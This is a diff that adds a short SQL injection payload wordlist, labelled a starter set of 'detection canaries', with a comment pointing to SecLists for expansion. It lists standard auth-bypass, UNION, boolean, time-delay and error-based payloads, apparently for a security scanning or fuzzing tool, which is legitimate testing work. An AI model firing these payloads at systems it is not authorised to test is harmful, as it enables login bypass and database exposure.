@@ -1,0 +1,31 @@
+# Udjat STARTER set — curated detection canaries (auth-bypass/union/error/time shapes).
+# Replace/extend on Kali with SecLists, e.g.:
+#   cp /usr/share/seclists/Fuzzing/SQLi/*.txt sqli.txt  (after: apt install seclists)
+'
+"
+' OR '1'='1
+' OR '1'='1' --
+' OR '1'='1' /*
+" OR "1"="1
+" OR "1"="1" --
+admin' --
+admin' #
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT 1,2,3--
+' UNION ALL SELECT NULL,NULL,NULL--
+1 AND 1=1
+1 AND 1=2
+1' AND '1'='1
+1' AND '1'='2
+' AND SLEEP(5)--
+'; WAITFOR DELAY '0:0:5'--
+1; SELECT pg_sleep(5)--
+' OR SLEEP(5)--
+'||(SELECT 'x' FROM DUAL WHERE SLEEP(5))||'
+1' ORDER BY 1--
+1' ORDER BY 10--
+' HAVING 1=1--
+CAST((SELECT version()) AS INT)--
+' AND EXTRACTVALUE(1,CONCAT(0x5c,version()))--
+' AND 1=CONVERT(INT,(SELECT @@version))--
